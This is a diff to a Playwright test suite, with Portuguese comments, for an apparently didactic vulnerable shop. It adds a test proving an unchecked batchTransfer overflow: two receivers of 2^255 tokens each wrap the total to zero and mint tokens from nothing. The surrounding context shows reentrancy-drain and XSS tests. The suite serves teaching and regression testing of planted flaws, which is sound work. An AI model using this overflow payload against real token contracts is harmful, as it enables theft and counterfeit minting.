@@ -1,6 +1,8 @@
 // Provas das 4 falhas PLANTADAS nesta loja didatica (nao e um scanner: cada teste conhece a falha).
 // Contra SHOP_MODE=vulnerable a falha DEVE ser explorada (PASS = prova); contra fixed DEVE ser bloqueada.
 import { test, expect } from '@playwright/test';
+import { encodeFunctionData, parseAbi } from 'viem';
+import { generatePrivateKey, privateKeyToAddress } from 'viem/accounts';
 import { MODE, MOCK, chainTools, fakeHash, newSession, order } from './helpers.js';
 
 const VULN = MODE === 'vulnerable';
@@ -85,6 +87,23 @@ test('reentrancy: cofre manda ETH antes de zerar o saldo, atacante drena so no m
   const stolen = await t.pub.readContract({ address: attacker, abi: [{ name: 'stolenBalance', type: 'function', stateMutability: 'view', inputs: [], outputs: [{ type: 'uint256' }] }], functionName: 'stolenBalance' });
   // vulneravel: a reentrada drena mais do que o 1 ETH depositado. corrigido: so recebe o proprio deposito.
   expect(stolen > t.parseEther('1'), `ETH roubado: ${stolen}`).toBe(VULN);
+});
+
+test('overflow: batchTransfer com unchecked cria tokens do nada, so no modo vulneravel', async () => {
+  if (MOCK) return;
+  const t = await chainTools();
+  const abi = parseAbi(['function batchTransfer(address[] receivers, uint256 value)', 'function balanceOf(address) view returns (uint256)']);
+  const token = t.lab.unchecked[MODE];
+  // receptores novos a cada execucao: `balanceOf += valor` e checado, reusar um receptor estouraria na 2a vez
+  const [r1, r2] = [privateKeyToAddress(generatePrivateKey()), privateKeyToAddress(generatePrivateKey())];
+  const half = 2n ** 255n; // 2 receptores x 2^255 = 2^256 -> 0 dentro do unchecked
+  // gas fixo: se reverter, a tx e minerada mesmo assim (sem depender do estimateGas)
+  const hash = await t.wallet.sendTransaction({ to: token, data: encodeFunctionData({ abi, functionName: 'batchTransfer', args: [[r1, r2], half] }), gas: 200000n });
+  const receipt = await t.pub.waitForTransactionReceipt({ hash });
+  const passou = receipt.status === 'success';
+  expect(passou, 'batchTransfer sem saldo').toBe(VULN);
+  const bal = await t.pub.readContract({ address: token, abi, functionName: 'balanceOf', args: [r1] });
+  expect(bal >= half, `saldo criado do nada: ${bal}`).toBe(VULN);
 });
 
 test('xss: script injetado no termo da busca', async ({ page }) => {
